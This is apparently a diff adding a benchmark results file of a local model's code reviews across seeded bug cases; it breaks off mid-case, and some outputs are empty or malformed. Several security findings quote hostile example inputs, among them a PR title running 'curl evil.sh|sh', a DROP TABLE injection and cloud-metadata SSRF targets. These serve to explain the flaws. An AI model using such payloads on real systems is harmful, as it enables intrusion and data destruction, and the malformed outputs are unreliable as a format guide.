@@ -1,0 +1,311 @@
+{
+ "label": "hard/llamacpp__12g-qwen3.8-27b-q3kxl-mtp",
+ "model": "local",
+ "extra": {},
+ "cases": {
+  "cache-invalidation-bulk-path": {
+   "seconds": 338.86,
+   "first_token_seconds": 7.4,
+   "prompt_tokens": 4863,
+   "completion_tokens": 3009,
+   "prefill_tok_s": 657.2,
+   "decode_tok_s": 9.1,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/catalog/service.ts\n      issue_header: |\n        Stale Cache\n      issue_content: |\n        `bulkUpdatePrices` updates prices in the database but never invalidates the Redis cache. Since `getProduct` reads from cache first, any product whose price was changed via the bulk endpoint will serve the old price for up to `PRODUCT_TTL_SECONDS` (1 hour). The `invalidateMany` helper was added to `cache.ts` for exactly this purpose but is never called. Add `await invalidateMany(ids)` after the query and import `invalidateMany` from `./cache` (line 3).\n      start_line: 45\n      end_line: 60\n      existing_code: |\n        export async function bulkUpdatePrices(changes: PriceChange[]): Promise<number> {\n          if (changes.length === 0) {\n            return 0\n          }\n          const ids = changes.map((change) => change.id)\n          const prices = changes.map((change) => change.priceCents)\n          const { rowCount } = await db.query(\n            `UPDATE products AS p\n                SET price_cents = v.price_cents, updated_at = now()\n               FROM (SELECT unnest($1::uuid[]) AS id, unnest($2::int[]) AS price_cents) AS v\n              WHERE p.id = v.id`,\n            [ids, prices],\n          )\n          log.info({ requested: changes.length, updated: rowCount }, 'bulk price update applied')\n          return rowCount\n        }\n      improved_code: |\n        export async function bulkUpdatePrices(changes: PriceChange[]): Promise<number> {\n          if (changes.length === 0) {\n            return 0\n          }\n          const ids = changes.map((change) => change.id)\n          const prices = changes.map((change) => change.priceCents)\n          const { rowCount } = await db.query(\n            `UPDATE products AS p\n                SET price_cents = v.price_cents, updated_at = now()\n               FROM (SELECT unnest($1::uuid[]) AS id, unnest($2::int[]) AS price_cents) AS v\n              WHERE p.id = v.id`,\n            [ids, prices],\n          )\n          await invalidateMany(ids)\n          log.info({ requested: changes.length, updated: rowCount }, 'bulk price update applied')\n          return rowCount\n        }\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 9681
+  },
+  "clean-ci-quoted-shell": {
+   "seconds": 662.78,
+   "first_token_seconds": 4.22,
+   "prompt_tokens": 3884,
+   "completion_tokens": 6738,
+   "prefill_tok_s": 921.3,
+   "decode_tok_s": 10.2,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 24632
+  },
+  "clean-cors-url-parse": {
+   "seconds": 924.27,
+   "first_token_seconds": 5.33,
+   "prompt_tokens": 0,
+   "completion_tokens": 0,
+   "prefill_tok_s": 0.0,
+   "decode_tok_s": 0.0,
+   "finish": "time_limit",
+   "content": "",
+   "reasoning_chars": 7897
+  },
+  "clean-money-integer-cents": {
+   "seconds": 844.61,
+   "first_token_seconds": 115.76,
+   "prompt_tokens": 6138,
+   "completion_tokens": 5115,
+   "prefill_tok_s": 53.0,
+   "decode_tok_s": 7.0,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 14913
+  },
+  "clean-python-list-materialised": {
+   "seconds": 176.23,
+   "first_token_seconds": 17.54,
+   "prompt_tokens": 4128,
+   "completion_tokens": 2685,
+   "prefill_tok_s": 235.3,
+   "decode_tok_s": 16.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-1-5]: 2\n  relevant_tests: \"Yes\"\n  key_issues_to_review: []\n  security_concerns: \"No\"\n```",
+   "reasoning_chars": 10305
+  },
+  "clean-rn-hooks-refactor": {
+   "seconds": 521.28,
+   "first_token_seconds": 5.75,
+   "prompt_tokens": 5826,
+   "completion_tokens": 6381,
+   "prefill_tok_s": 1012.5,
+   "decode_tok_s": 12.4,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: \"Yes\"\n  key_issues_to_review: []\n  security_concerns: \"No\"\n```",
+   "reasoning_chars": 24757
+  },
+  "clean-sort-whitelist": {
+   "seconds": 471.93,
+   "first_token_seconds": 22.9,
+   "prompt_tokens": 4723,
+   "completion_tokens": 5090,
+   "prefill_tok_s": 206.2,
+   "decode_tok_s": 11.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: \"Yes\"\n  key_issues_to_review: []\n  security_concerns: \"No\"\n```",
+   "reasoning_chars": 17921
+  },
+  "clean-ssrf-guarded-webhook": {
+   "seconds": 900.14,
+   "first_token_seconds": 10.03,
+   "prompt_tokens": 0,
+   "completion_tokens": 0,
+   "prefill_tok_s": 0.0,
+   "decode_tok_s": 0.0,
+   "finish": "time_limit",
+   "content": "",
+   "reasoning_chars": 32331
+  },
+  "clean-upsert-membership": {
+   "seconds": 372.1,
+   "first_token_seconds": 4.69,
+   "prompt_tokens": 4682,
+   "completion_tokens": 3755,
+   "prefill_tok_s": 998.3,
+   "decode_tok_s": 10.2,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: \"Yes\"\n  key_issues_to_review: []\n  security_concerns: \"No\"\n```",
+   "reasoning_chars": 15059
+  },
+  "cors-regex-unanchored": {
+   "seconds": 719.09,
+   "first_token_seconds": 5.82,
+   "prompt_tokens": 4281,
+   "completion_tokens": 9055,
+   "prefill_tok_s": 735.2,
+   "decode_tok_s": 12.7,
+   "finish": "stop",
+   "content": "review:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/http/cors.ts\n      issue_header: |\n        CORS origin regex\n      issue_content: |\n        The origin regex is not anchored at the end, so origins like `https://example.com.evil.com` or `https://sub.example.com.evil.com` match and receive CORS allow headers with credentials. Anchor the pattern (and optionally allow an explicit port) to restrict it to the intended domain and subdomains.\n      start_line: 5\n      end_line: 5\n      existing_code: |\n        const ORIGIN_PATTERN = /^https:\\/\\/([a-z0-9-]+\\.)?example\\.com/\n      improved_code: |\n        const ORIGIN_PATTERN = /^https:\\/\\/([a-z0-9-]+\\.)?example\\.com(:\\d+)?$/\n    - relevant_file: |\n        src/http/cors.ts\n      issue_header: |\n        Dev origins in production\n      issue_content: |\n        `isAllowedOrigin` allows any origin in `config.devOrigins` regardless of environment. If `CORS_DEV_ORIGINS` is set in production, it bypasses the strict https `example.com` pattern and can allow non-https or arbitrary configured origins with credentials.\n      start_line: 9\n      end_line: 14\n      existing_code: |\n        export function isAllowedOrigin(origin: string): boolean {\n          if (config.devOrigins.includes(origin)) {\n            return true\n          }\n          return ORIGIN_PATTERN.test(origin)\n        }\n      improved_code: |\n        export function isAllowedOrigin(origin: string): boolean {\n          if (config.env !== 'production' && config.devOrigins.includes(origin)) {\n            return true\n          }\n          return ORIGIN_PATTERN.test(origin)\n        }\n  security_concerns: |\n    CORS origin validation: the unanchored regex in `src/http/cors.ts` allows foreign origins that contain `example.com` as a prefix, such as `https://example.com.evil.com`, to be treated as allowed. Because the middleware reflects the origin and sets `Access-Control-Allow-Credentials: true`, a malicious site could make credentialed cross-origin requests if it can craft or be served from such an origin. Additionally, `config.devOrigins` bypasses the strict pattern in all environments if `CORS_DEV_ORIGINS` is set.",
+   "reasoning_chars": 35311
+  },
+  "cursor-equal-timestamps": {
+   "seconds": 260.84,
+   "first_token_seconds": 4.09,
+   "prompt_tokens": 4416,
+   "completion_tokens": 2646,
+   "prefill_tok_s": 1079.1,
+   "decode_tok_s": 10.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-1]: 3\n  relevant_tests: \"Yes\"\n  key_issues_to_review:\n    - relevant_file: \"src/feed/routes.ts\"\n      issue_header: \"Cursor skips items with same timestamp\"\n      issue_content: \"The cursor encodes only `createdAt`, and the repository query filters with `created_at < $2`. When multiple activities share the same `createdAt` value, any items beyond the first page that have that same timestamp are permanently skipped. This is not a theoretical edge case: the batch import in `import.ts` assigns a single `importedAt` to all 200 items in a chunk, so after importing even one chunk, only the first 30 of those 200 items are reachable via the feed API. The cursor should encode a composite key (e.g. `createdAt` + `id`) and the query should use a corresponding composite comparison (`(created_at, id) < ($2, $3)`).\"\n      start_line: 18\n      end_line: 21\n      existing_code: \"  const rows = await listActivity(req.user.orgId, before, PAGE_SIZE + 1)\\n  const items = rows.slice(0, PAGE_SIZE)\\n  const nextCursor = rows.length > PAGE_SIZE ? encodeCursor(items[items.length - 1].createdAt) : null\\n  res.json({ items, nextCursor })\"\n      improved_code: \"  const rows = await listActivity(req.user.orgId, before, PAGE_SIZE + 1)\\n  const items = rows.slice(0, PAGE_SIZE)\\n  const last = items[items.length - 1]\\n  const nextCursor = rows.length > PAGE_SIZE ? encodeCursor(last.createdAt, last.id) : null\\n  res.json({ items, nextCursor })\"\n    - relevant_file: \"src/feed/cursor.ts\"\n      issue_header: \"Cursor format lacks tiebreaker\"\n      issue_content: \"`encodeCursor`/`decodeCursor` only carry a single timestamp string. To fix the pagination gap, the cursor needs to also carry the row `id` so the repository can use a composite `(created_at, id)` comparison. The current single-value format cannot distinguish between rows that share a `createdAt`.\"\n      start_line: 2\n      end_line: 13\n      existing_code: \"export function encodeCursor(createdAt: string): string {\\n  return Buffer.from(createdAt, 'utf8').toString('base64url')\\n}\\n\\nexport function decodeCursor(cursor: string): string | null {\\n  try {\\n    const value = Buffer.from(cursor, 'base64url').toString('utf8')\\n    return Number.isNaN(Date.parse(value)) ? null : new Date(value).toISOString()\\n  } catch {\\n    return null\\n  }\\n}\"\n      improved_code: \"export function encodeCursor(createdAt: string, id: string): string {\\n  return Buffer.from(`${createdAt}|${id}`, 'utf8').toString('base64url')\\n}\\n\\nexport function decodeCursor(cursor: string): { createdAt: string; id: string } | null {\\n  try {\\n    const value = Buffer.from(cursor, 'base64url').toString('utf8')\\n    const sep = value.lastIndexOf('|')\\n    if (sep === -1) return null\\n    const createdAt = value.slice(0, sep)\\n    const id = value.slice(sep + 1)\\n    if (Number.isNaN(Date.parse(createdAt)) || !id) return null\\n    return { createdAt: new Date(createdAt).toISOString(), id }\\n  } catch {\\n    return null\\n  }\\n}\"\n  security_concerns: \"No\"\n```",
+   "reasoning_chars": 7231
+  },
+  "dst-day-boundary": {
+   "seconds": 801.65,
+   "first_token_seconds": 7.76,
+   "prompt_tokens": 5392,
+   "completion_tokens": 4704,
+   "prefill_tok_s": 694.5,
+   "decode_tok_s": 5.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/reports/usage.ts\n      issue_header: |\n        DST Bug\n      issue_content: |\n        `dayBuckets` advances the cursor by a fixed 24 hours, but a local day is not 24 hours on DST transition days. On a spring-forward day the next bucket starts at 01:00 local instead of midnight, so events between midnight and 01:00 are assigned to the previous day's bucket. On a fall-back day the next bucket starts at 23:00 local on the *same* day, producing two buckets with the same `day` label and skipping the correct next-day boundary. The existing tests only cover January dates (no DST transition), so this is not caught. Fix by advancing to the next local midnight via `startOfLocalDay` instead of adding a flat 24 h.\n      start_line: 39\n      end_line: 39\n      existing_code: |\n        cursor = new Date(cursor.getTime() + 24 * 60 * 60 * 1000)\n      improved_code: |\n        cursor = startOfLocalDay(new Date(cursor.getTime() + 24 * 60 * 60 * 1000), timeZone)\n    - relevant_file: |\n        src/reports/usage.ts\n      issue_header: |\n        Performance\n      issue_content: |\n        The row-to-bucket assignment in `dailyUsage` uses `buckets.find(...)` inside a loop over all rows, making it O(rows × days). For a customer with a large number of usage events over a wide date range this becomes a noticeable cost. A binary search over the sorted bucket starts (or a simple index computed from the offset) would reduce this to O(rows log days).\n      start_line: 57\n      end_line: 61\n      existing_code: |\n        for (const row of result.rows as UsageRow[]) {\n          const bucket = buckets.find((b) => row.occurred_at >= b.start && row.occurred_at < b.end)\n          if (bucket) {\n            bucket.units += row.units\n          }\n        }\n      improved_code: |\n        for (const row of result.rows as UsageRow[]) {\n          let lo = 0, hi = buckets.length - 1\n          while (lo < hi) {\n            const mid = (lo + hi) >> 1\n            if (row.occurred_at < buckets[mid].start) hi = mid\n            else lo = mid + 1\n          }\n          const bucket = buckets[lo]\n          if (bucket && row.occurred_at >= bucket.start && row.occurred_at < bucket.end) {\n            bucket.units += row.units\n          }\n        }\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 11862
+  },
+  "email-case-uniqueness": {
+   "seconds": 163.93,
+   "first_token_seconds": 5.31,
+   "prompt_tokens": 5135,
+   "completion_tokens": 2039,
+   "prefill_tok_s": 966.4,
+   "decode_tok_s": 12.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: \"Yes\"\n  key_issues_to_review:\n    - relevant_file: |\n        src/auth/users.ts\n      issue_header: |\n        Missing email normalization\n      issue_content: |\n        `registerUser` trims the email but does not lowercase it (`input.email.trim()`), whereas the old code did `input.email.trim().toLowerCase()`. The `normalizeEmail` helper is used in `login` and `requestPasswordReset` but was not applied here. Because PostgreSQL `text` columns are case-sensitive, a user registering with `Ann@Example.COM` is stored with that exact casing. A subsequent login with `ann@example.com` (which `login` normalizes to lowercase) will not match the stored value, so the user cannot log in. The new unique index also fails to prevent case-variant duplicates.\n      start_line: 43\n      end_line: 43\n      existing_code: |\n    const email = input.email.trim()\n      improved_code: |\n    const email = normalizeEmail(input.email)\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 7229
+  },
+  "gha-github-script-injection": {
+   "seconds": 522.66,
+   "first_token_seconds": 3.19,
+   "prompt_tokens": 3663,
+   "completion_tokens": 4968,
+   "prefill_tok_s": 1148.3,
+   "decode_tok_s": 9.6,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: \"Yes\"\n  key_issues_to_review:\n    - relevant_file: \".github/workflows/pr-triage.yml\"\n      issue_header: \"Code Injection\"\n      issue_content: >\n        The PR title is interpolated directly into the JavaScript script via\n        `${{ github.event.pull_request.title }}`. A title containing a double\n        quote (e.g. `feat: x\"; require('child_process').execSync('id'); //`)\n        breaks out of the string literal and executes arbitrary code in the\n        workflow runner. Even a benign title with a quote causes a syntax\n        error. Use `context.payload.pull_request.title` inside the script\n        instead of template interpolation.\n      start_line: 41\n      end_line: 41\n      existing_code: \"            const title = \\\"${{ github.event.pull_request.title }}\\\"\"\n      improved_code: \"            const title = context.payload.pull_request.title\"\n    - relevant_file: \".github/workflows/pr-triage.yml\"\n      issue_header: \"Label Sync Conflict\"\n      issue_content: >\n        `sync-labels: true` on the `actions/labeler` step removes any label\n        not present in `labeler.yml`. The subsequent \"Label by title\" step\n        adds `type:*` and `breaking` labels, which are not in the labeler\n        config. On every re-trigger (synchronize, edited, reopened) the\n        labeler runs first and strips those labels before the title step\n        re-adds them. This causes label flicker and means the labels are lost\n        if the title step fails or is skipped. Consider removing\n        `sync-labels: true` or managing the dynamic labels outside the\n        labeler.\n      start_line: 34\n      end_line: 34\n  security_concerns: >\n  Code injection via PR title: The line\n  `const title = \"${{ github.event.pull_request.title }}\"` in the\n  `github-script` step interpolates the untrusted PR title directly into\n  executable JavaScript. A crafted title containing a double quote and\n  arbitrary JS (e.g. `feat: x\"; require('child_process').execSync('curl evil.sh|sh'); //`)\n  would execute that code in the workflow runner with the permissions granted\n  to the workflow (`contents: read`, `pull-requests: write`). The fix is to\n  read the title from `context.payload.pull_request.title` inside the script\n  rather than via `${{ }}` template interpolation.\n```",
+   "reasoning_chars": 17381
+  },
+  "jwt-aud-includes-substring": {
+   "seconds": 900.0,
+   "first_token_seconds": 4.43,
+   "prompt_tokens": 0,
+   "completion_tokens": 0,
+   "prefill_tok_s": 0.0,
+   "decode_tok_s": 0.0,
+   "finish": "time_limit",
+   "content": "",
+   "reasoning_chars": 37210
+  },
+  "money-cents-float": {
+   "seconds": 378.78,
+   "first_token_seconds": 4.99,
+   "prompt_tokens": 4407,
+   "completion_tokens": 5496,
+   "prefill_tok_s": 882.6,
+   "decode_tok_s": 14.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: \"Yes\"\n  key_issues_to_review:\n    - relevant_file: |\n        src/invoicing/totals.ts\n      issue_header: |\n        Floating-point truncation\n      issue_content: |\n        `toCents` uses `Math.floor`, which truncates the floating-point representation of exact cent values. For example, `Math.floor(parseFloat(\"19.99\") * 100)` yields `1998` instead of `1999` because `19.99 * 100` is `1998.9999999999998` in IEEE 754. This silently undercharges by a cent for many common prices (any value whose binary representation is slightly below the true value, e.g. 19.99, 1.07, 0.07). The same error propagates through `lineTotal` and `sumNet`, so both per-line and total `netCents`/`grossCents` can be off. Using `Math.round` instead of `Math.floor` is safe here because the inputs are expected to have at most two decimal places, so the true product is always an exact integer number of cents and the float error is always well under 0.5.\n      start_line: 10\n      end_line: 10\n      existing_code: |\n        return Math.floor(parseFloat(String(amount)) * 100)\n      improved_code: |\n        return Math.round(parseFloat(String(amount)) * 100)\n    - relevant_file: |\n        src/invoicing/totals.ts\n      issue_header: |\n        Line/total inconsistency\n      issue_content: |\n        Per-line `netCents` values are computed independently via `toCents(parseFloat(item.unitPrice) * item.qty)`, while the invoice-level `netCents` is computed via `toCents(sumNet(...))` where `sumNet` accumulates in decimal space before converting. Because each path performs a different sequence of floating-point operations, the sum of `lines[].netCents` can differ from `netCents` by one cent for some item combinations. This means a PDF or receipt that lists per-line amounts alongside the total can show a one-cent discrepancy. Computing `netCents` as the sum of the already-rounded line values (i.e. `lines.reduce((s, l) => s + l.netCents, 0)`) would guarantee consistency.\n      start_line: 21\n      end_line: 27\n      existing_code: |\n        export function computeTotals(invoice: Invoice): InvoiceTotals {\n          const lines = invoice.items.map(lineTotal)\n          const net = sumNet(invoice.items)\n          const gross = net * VAT_MULTIPLIER\n          const netCents = toCents(net)\n          const grossCents = toCents(gross)\n          return { lines, netCents, taxCents: grossCents - netCents, grossCents }\n        }\n      improved_code: |\n        export function computeTotals(invoice: Invoice): InvoiceTotals {\n          const lines = invoice.items.map(lineTotal)\n          const netCents = lines.reduce((sum, line) => sum + line.netCents, 0)\n          const grossCents = Math.round(netCents * VAT_MULTIPLIER)\n          return { lines, netCents, taxCents: grossCents - netCents, grossCents }\n        }\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 14112
+  },
+  "non-idempotent-payment-retry": {
+   "seconds": 391.03,
+   "first_token_seconds": 5.46,
+   "prompt_tokens": 5049,
+   "completion_tokens": 3444,
+   "prefill_tok_s": 924.6,
+   "decode_tok_s": 8.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/payments/client.ts\n      issue_header: |\n        Duplicate charge risk\n      issue_content: |\n        `createCharge` is a POST request wrapped in `withRetry` but does not send an `Idempotency-Key` header (unlike `refund`, which does). If the PSP processes the charge but the response is lost (timeout) or a 5xx is returned, the retry will submit the same POST again, resulting in a duplicate charge. In a payment system this is a correctness bug, not just a performance concern. The fix is to add an idempotency key to the charge request (e.g. derived from the input or passed in as a parameter), or to exclude non-idempotent POSTs from retry.\n      start_line: 45\n      end_line: 56\n      existing_code: |\n  export function createCharge(input: ChargeInput): Promise<Charge> {\n    return withRetry(\n      () =>\n        request<Charge>('POST', '/charges', {\n          amount: input.amountCents,\n          currency: input.currency,\n          customer: input.customerId,\n          description: input.description,\n        }),\n      RETRY,\n    )\n  }\n      improved_code: |\n  export function createCharge(input: ChargeInput): Promise<Charge> {\n    return request<Charge>(\n      'POST',\n      '/charges',\n      {\n        amount: input.amountCents,\n        currency: input.currency,\n        customer: input.customerId,\n        description: input.description,\n      },\n      { 'Idempotency-Key': input.idempotencyKey },\n    )\n  }\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 11944
+  },
+  "order-by-injection": {
+   "seconds": 265.19,
+   "first_token_seconds": 5.17,
+   "prompt_tokens": 4832,
+   "completion_tokens": 3337,
+   "prefill_tok_s": 934.9,
+   "decode_tok_s": 12.8,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/customers/repository.ts\n      issue_header: |\n        SQL Injection\n      issue_content: |\n        The `sort` parameter is interpolated directly into the SQL string in `listCustomers` (`ORDER BY ${sort} ${dir}`) without any whitelist validation. Unlike `listContacts`, which resolves the sort key through `CONTACT_SORT_COLUMNS`, there is no equivalent guard here. An attacker can supply an arbitrary `?sort=...` query parameter (e.g. `?sort=c.created_at; DROP TABLE customers; --`) and inject SQL. A `CUSTOMER_SORT_COLUMNS` whitelist constant (analogous to `CONTACT_SORT_COLUMNS`) should be added and used to resolve the column before interpolation. The route's default sort value should also change from `'c.created_at'` to the whitelist key (e.g. `'created'`).\n      start_line: 62\n      end_line: 62\n      existing_code: |\n      ORDER BY ${sort} ${dir}\n      improved_code: |\n      ORDER BY ${column} ${dir}\n  security_concerns: |\n    SQL injection: In `listCustomers` (src/customers/repository.ts), the `sort` value from the HTTP query parameter is interpolated directly into the SQL string (`ORDER BY ${sort} ${dir}`) with no whitelist or parameterization. An attacker can send a crafted `?sort=` value to execute arbitrary SQL. The `dir` value is safe (constrained to `ASC`/`DESC` in the route), but `sort` is not. The fix is to add a `CUSTOMER_SORT_COLUMNS` whitelist (similar to the existing `CONTACT_SORT_COLUMNS`) and resolve the column through it before interpolation.\n```",
+   "reasoning_chars": 11031
+  },
+  "promise-all-partial-failure": {
+   "seconds": 900.03,
+   "first_token_seconds": 6.65,
+   "prompt_tokens": 0,
+   "completion_tokens": 0,
+   "prefill_tok_s": 0.0,
+   "decode_tok_s": 0.0,
+   "finish": "time_limit",
+   "content": "",
+   "reasoning_chars": 35547
+  },
+  "python-generator-twice": {
+   "seconds": 318.42,
+   "first_token_seconds": 4.43,
+   "prompt_tokens": 4379,
+   "completion_tokens": 3679,
+   "prefill_tok_s": 989.6,
+   "decode_tok_s": 11.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        etl/export_orders.py\n      issue_header: |\n        Generator exhausted\n      issue_content: |\n        `export_rows` iterates `rows` twice: first with `sum(1 for _ in rows)` to count, then with `writer.writerows(rows)` to write. In `main()`, `rows` is a generator expression, so the first iteration exhausts it and `writerows` receives an empty iterable. The resulting CSV contains only the header row while the log reports the correct count. The existing test does not catch this because it passes a list (which is re-iterable). Fix by counting while writing instead of pre-counting.\n      start_line: 31\n      end_line: 38\n      existing_code: |\n        def export_rows(rows: Iterable[Row], target: Path) -> int:\n            count = sum(1 for _ in rows)\n            log.info(\"writing %d rows to %s\", count, target)\n            with target.open(\"w\", newline=\"\", encoding=\"utf-8\") as handle:\n                writer = csv.DictWriter(handle, fieldnames=FIELDS, extrasaction=\"ignore\")\n                writer.writeheader()\n                writer.writerows(rows)\n            return count\n      improved_code: |\n        def export_rows(rows: Iterable[Row], target: Path) -> int:\n            count = 0\n            with target.open(\"w\", newline=\"\", encoding=\"utf-8\") as handle:\n                writer = csv.DictWriter(handle, fieldnames=FIELDS, extrasaction=\"ignore\")\n                writer.writeheader()\n                for row in rows:\n                    writer.writerow(row)\n                    count += 1\n            log.info(\"writing %d rows to %s\", count, target)\n            return count\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 11686
+  },
+  "rn-stale-effect-deps": {
+   "seconds": 159.89,
+   "first_token_seconds": 6.03,
+   "prompt_tokens": 5491,
+   "completion_tokens": 2361,
+   "prefill_tok_s": 910.8,
+   "decode_tok_s": 15.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/screens/OrdersScreen.tsx\n      issue_header: |\n        Missing dependency\n      issue_content: |\n        The `useEffect` that fetches orders depends on `[customerId, page]` but omits `status`. When the user taps a status chip while already on page 1, `setPage(1)` is a no-op (page is already 1), so the effect never re-runs and the list keeps showing the old status's orders. The existing test only covers switching status from page 2, which masks this because `page` changes. Add `status` to the dependency array so the effect re-fires whenever the filter changes.\n      start_line: 40\n      end_line: 40\n      existing_code: |\n    }, [customerId, page])\n      improved_code: |\n    }, [customerId, status, page])\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 8057
+  },
+  "shell-rsync-quoted-flags": {
+   "seconds": 213.47,
+   "first_token_seconds": 3.23,
+   "prompt_tokens": 3399,
+   "completion_tokens": 3067,
+   "prefill_tok_s": 1052.7,
+   "decode_tok_s": 14.6,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        scripts/deploy.sh\n      issue_header: |\n        Broken rsync excludes\n      issue_content: |\n        The `EXCLUDES` variable stores single-quoted patterns as a string: `\"--exclude 'node_modules' --exclude '.git' --exclude '.env'\"`. When expanded unquoted in the `rsync` call, the shell does not re-interpret those single quotes as quoting syntax—they become literal characters in the exclude patterns. As a result, rsync receives patterns like `'node_modules'` (with the quote characters) instead of `node_modules`, so none of the excludes match. This means `node_modules`, `.git`, and critically `.env` are all synced to the host. Because `--delete` is also set, a local `.env` would overwrite the host's hand-managed environment file, contradicting the documented behaviour and risking secret leakage or a broken host configuration.\n      start_line: 11\n      end_line: 11\n      existing_code: |\n        EXCLUDES=\"--exclude 'node_modules' --exclude '.git' --exclude '.env'\"\n      improved_code: |\n        EXCLUDES=(--exclude node_modules --exclude .git --exclude .env)\n    - relevant_file: |\n        scripts/deploy.sh\n      issue_header: |\n        Unquoted array expansion\n      issue_content: |\n        If `EXCLUDES` is changed to an array (as the fix above suggests), the `rsync` invocation on line 30 still uses the unquoted `$EXCLUDES` form. That would expand to a single word (the first element) under `set -u` or simply misbehave. The call site must be updated to `\"${EXCLUDES[@]}\"` so each array element is passed as a separate argument.\n      start_line: 30\n      end_line: 30\n      existing_code: |\n        rsync -az --delete $EXCLUDES ./ \"$DEPLOY_HOST:$DEPLOY_PATH/\"\n      improved_code: |\n        rsync -az --delete \"${EXCLUDES[@]}\" ./ \"$DEPLOY_HOST:$DEPLOY_PATH/\"\n  security_concerns: |\n    Sensitive information exposure: The `.env` exclusion is broken due to the literal-quote issue in the `EXCLUDES` variable. A local `.env` file (which may contain API keys, database passwords, etc.) would be rsynced to the remote host, overwriting the host's independently managed environment file. The docs explicitly state the host `.env` \"is never touched by a deploy,\" so this is both a data-integrity and a secret-leakage risk.\n```",
+   "reasoning_chars": 9431
+  },
+  "ssrf-webhook-test": {
+   "seconds": 708.73,
+   "first_token_seconds": 7.64,
+   "prompt_tokens": 6725,
+   "completion_tokens": 4747,
+   "prefill_tok_s": 880.5,
+   "decode_tok_s": 6.8,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: \"Yes\"\n  key_issues_to_review:\n    - relevant_file: \"src/webhooks/routes.ts\"\n      issue_header: \"SSRF Vulnerability\"\n      issue_content: >\n        The `/webhooks/test` endpoint fetches a user-supplied `url` without calling\n        `assertPublicUrl`, unlike the `createWebhook` path which validates the target.\n        An authenticated user can point this endpoint at internal addresses (e.g.\n        `http://169.254.169.254/latest/meta-data/` for cloud instance metadata, or\n        `http://127.0.0.1:<port>/` for internal services), turning the server into an\n        SSRF proxy. The test file itself exercises `http://127.0.0.1:1/unreachable`,\n        confirming the endpoint reaches arbitrary hosts. Add `await assertPublicUrl(url)`\n        before the `fetch` call (and import `assertPublicUrl` from `./url-guard` alongside\n        the existing `UnsafeUrlError` import).\n      start_line: 50\n      end_line: 57\n      existing_code: |\n        try {\n          const response = await fetch(url, {\n            method: 'POST',\n            redirect: 'follow',\n            headers: { 'Content-Type': 'application/json', 'User-Agent': 'Acme-Webhooks/1.0' },\n            body: payload,\n            signal: AbortSignal.timeout(5000),\n          })\n      improved_code: |\n        try {\n          await assertPublicUrl(url)\n          const response = await fetch(url, {\n            method: 'POST',\n            redirect: 'follow',\n            headers: { 'Content-Type': 'application/json', 'User-Agent': 'Acme-Webhooks/1.0' },\n            body: payload,\n            signal: AbortSignal.timeout(5000),\n          })\n    - relevant_file: \"src/webhooks/redeliver.ts\"\n      issue_header: \"Duplicate Deliveries\"\n      issue_content: >\n        `nextBatch` selects pending deliveries without any row-level locking or claiming\n        mechanism (e.g. `FOR UPDATE SKIP LOCKED` inside a transaction). If `redeliverPending`\n        is ever invoked concurrently (multiple worker instances, overlapping cron runs, or\n        a manual trigger alongside the scheduler), the same delivery rows can be picked up\n        by two workers and delivered twice. The fix requires wrapping the select and the\n        subsequent status update in a single transaction with `FOR UPDATE SKIP LOCKED`,\n        which is a structural change beyond a one-line query edit.\n      start_line: 22\n      end_line: 33\n  security_concerns: >\n  SSRF: The `POST /webhooks/test` endpoint (routes.ts, lines 50-57) performs a `fetch`\n  on a user-supplied URL with no SSRF protection. The `assertPublicUrl` guard is applied\n  in `createWebhook` but is absent here, allowing an authenticated tenant to probe\n  internal network addresses (cloud metadata endpoints, localhost services, private\n  subnets) through the 